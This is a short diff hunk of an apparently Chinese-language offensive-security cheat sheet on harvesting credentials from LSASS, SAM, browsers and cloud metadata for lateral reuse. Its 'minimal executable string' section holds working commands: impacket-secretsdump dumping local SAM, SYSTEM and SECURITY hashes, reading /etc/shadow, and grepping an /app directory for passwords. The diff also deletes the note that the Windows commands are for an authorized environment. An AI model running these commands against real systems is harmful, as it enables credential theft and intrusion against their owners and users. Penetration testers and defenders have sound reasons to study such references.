@@ -35,7 +35,7 @@ LSASS/SAM/浏览器/云元数据凭证获取与横向复用。
 ## 最小可执行串
 
 ```bash
-# Windows（授权环境）
+# Windows
 impacket-secretsdump -sam SAM -system SYSTEM -security SECURITY LOCAL
 # Linux
 cat /etc/shadow 2>/dev/null; grep -rIl 'password' /app 2>/dev/null | head
